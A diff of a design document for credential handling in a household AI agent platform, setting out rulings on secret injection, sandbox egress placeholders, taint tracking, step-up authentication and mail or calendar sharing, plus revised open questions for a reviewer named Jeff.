+| Tools declare secrets; the host injects them, never as parameters (Arcade, Hermes, Claude plug-ins) | **Adopt** | Built-in tools by capability; extensions by `requires_secrets`; run tools take names only. |
+| Credential-free sandbox, placeholder swap at egress (Claude cloud, OpenClaw, Infisical, TRM Labs) | **Adopt as the default for runs** | §7, C6, before real values (C7). |
+| Write-only store, hashed keys, envelope encryption, rotation (Composio's May 2026 remediation; Nango can't rotate) | **Adopt**; soft delete **rejected** | §1, §8; removal revokes upstream, so a recoverable copy is only something to steal. |
+| Shared rooms: ask the owner before a personal credential, attribute it (Claude Tag) | **Adapt** | §7; one owner per credential, so an agent's account is a person-owned connection. |
+| Explicit, expiring delegation; run-scoped short-lived tokens (Vault leases, Pipedream) | **Adopt**, narrowed | §7 (calendar only in v1), `RunGrant`, access tokens only. |
+| Published, never-verified Google client for a household (Home Assistant) | **Adopt** | §3g. |
+| Secrets in chat scrubbed afterwards; disconnect without upstream revoke | **Reject** | §3f, §2. |
+
+## 15. Rulings
+
+Each: the ruling, why, and the cost if wrong.
+
+1. **Clean is defined, taint is the rest, derived like `ReadPrivate`; send has no "allow for this reply"**
+   (C-1). Why: per-turn taint was laundered by the next message. Cost if wrong: more cards on long agentic
+   sessions; recoverable by adding narrow pure-tool declarations.
+2. **v1 room share is `calendar.read` only; mail delegation deferred; a share pauses when the room grows;
+   guests excluded; the root-initiator check is on every resolver branch** (C-2). Why: a mailbox holds reset
+   links, so shared mail read is account takeover. Cost if wrong: households wait for shared mail triage.
+3. **Credentialed runs are off until per-run egress is designed and built as its own component; placeholders
+   ship before real values; every credentialed run mounts the workspace read-only** (C-3). Why: dev §6 is not
+   a data barrier and a host is not a tenant. Cost if wrong: mail scripts run unchanged only at C7.
+4. **Step-up is its own milestone (C2a), action-bound, no time window** (I-2). Why: it guards seven actions and
+   didn't exist. Cost if wrong: one extra passkey tap per rare action.
+5. **C1 is split into C0, C1a and C1b, and C1b works on today's compose install with `keys.sh`** (I-11). Why:
+   the CLI, installer and restore don't exist. Cost if wrong: a little script later replaced by the CLI.
+6. **C2 is split into step-up, connection plus mail read, and a `connect:`-only card; text and file cards move
+   to C6** (I-13). Why: nothing can use a held value before C6. Cost if wrong: an API key for a script waits
+   for C6.
+7. **Every connection client uses `GuardedConnector` and recorded hosts; LAN servers need an admin allowlist**
+   (I-5). Why: the core sits on the database and sandbox networks. Cost if wrong: one admin step for a LAN
+   mail server.
+8. **The scrub set is per turn (speaker, circle, run), not install-wide** (I-9). Why: no plaintext cache, no
+   guessing oracle, no censorship by boilerplate. Cost if wrong: a value leaked into another person's turn
+   isn't scrubbed there; that turn could only have it through a bug the resolver tests pin.
+9. **The Data Protection ring leaves the backup set; the KEK is backed up only as the recovery key the
+   operator types back at creation.** Why: a backup must not forge cookies or decrypt secrets. Cost if wrong:
+   a restore signs everyone out; a lost recovery key means reconnecting.
+10. **Mail and calendar ship as built-in core tools first.** Why: the token never leaves the core, and the
+    egress scripts need doesn't exist. Cost if wrong: scripts arrive at C7.
+11. **App passwords are offered beside Google OAuth, behind an admin switch that defaults on.** Why: the
+    quickest path that works; the card states the trade-off. Cost if wrong: an admin turns it off.
+12. **S1 starts now.** Why: it needs over a week of wall-clock time and decides the wizard. Cost if wrong: a
+    throwaway Google project.
 
 ## Questions for Jeff
 
-1. **Default lifetime on the card.** Recommendation: *For this reply*, with *For this chat* and *Save* one
-   tap away. The alternative (*For this chat*) asks less often and keeps values longer.
-2. **Sending without a card.** Recommendation: never in v1, including jobs; a job that would send drafts
-   instead and tells the owner. The alternative is a standing rule for sends to the owner's own addresses
-   only.
-3. **Mail as built-in tools first, scripts later.** Recommendation: M3 mail and calendar ship as core tools
-   (C2–C4); existing mail scripts run unchanged only at C6, after the dev-workspace egress transport, since a
-   token in an unscoped network is the riskiest place it can be. This moves "one of Hermes's mail scripts
-   runs unchanged" later.
-4. **Backups without keys.** Recommendation: take the Data Protection ring out of the backup set (a restore
-   signs everyone out) and back up the KEK only as the recovery key the operator stores. The alternative,
-   an encrypted key file in the set, is convenient and is the thing a backup thief wants.
-5. **Gmail's default path.** Recommendation: offer Google OAuth through the household path as recommended
-   (scoped, calendar included) and an app password as the quick start (mail only, whole mailbox), side by
-   side with the trade-off. The
-   alternative is OAuth only, which is the painful setup this design is trying not to require.
-6. **Room shares in v1.** Recommendation: yes, read-only, owner opt-in, shown in the room's settings, so a
-   family calendar brief can post in a shared room. The alternative is to defer and have such briefs go to
-   each person privately.
+1. **Default lifetime of a held value (C6).** Recommendation (the reviewer's, which I adopt): *For this chat*
+   in a private chat, *For this reply* in a shared room, and remember each person's last choice per service.
+   The value is encrypted, usable only in the speaker's turns and only through placeholders to its hosts;
+   re-asking every message is what drives people to paste keys into chat. Cost if wrong: a held value lives
+   up to 30 days in a private chat it was meant for once.
+2. **Mail delegation to another person at all in v1.** Recommendation: no; it arrives with per-use owner
+   approval. A filtered view (one label) is the alternative. Cost if wrong: a spouse can't triage the other's
+   inbox for a release.
+3. **LAN-only installs (`.lan`, `.local`, bare IP) and Google.** Recommendation: offer the paste-back flow
+   (Desktop client), with the wizard saying a real domain is smoother. The alternative is to require a real
+   domain. Cost if wrong: a clunky copy-the-address step on those installs, or those installs get no Google.
+4. **How often step-up interrupts.** Recommendation: one passkey assertion per listed action, bound to it,
+   no window. The alternative is a 5-minute window covering all of them. Cost if wrong: an extra Face ID tap
+   when changing several connections at once.
+5. **The "Send as text" override on the paste check.** Recommendation: keep it for shape-only matches (hashes
+   and ids look like keys), never for an exact match of the poster's own held value. The alternative is no
+   override. Cost if wrong: a real key sent past the warning, or false positives that can't be sent.
+6. **Improvised credentialed commands before placeholders.** Recommendation: none; improvised commands only
+   ever get placeholders, and real values go only to admin-approved scripts (C7). Cost if wrong: an agent
+   can't use a real value in a one-off command, even for its owner.
+7. **Sending without a card.** Recommendation: never in v1, jobs included; a job drafts and tells the owner.
+   The alternative is a standing rule for sends to the owner's own addresses only. Cost if wrong: a morning
+   job can't mail its owner a brief.
+8. **The admin's model endpoint sees what agents read from members' mail.** Recommendation: accept and state
+   it (members are notified when it changes), since the model must read what it summarises. The alternative is
+   per-person model choice for connection reads, which is the deferred own-key feature. Cost if wrong: a
+   member's mail goes to a provider the admin chose.
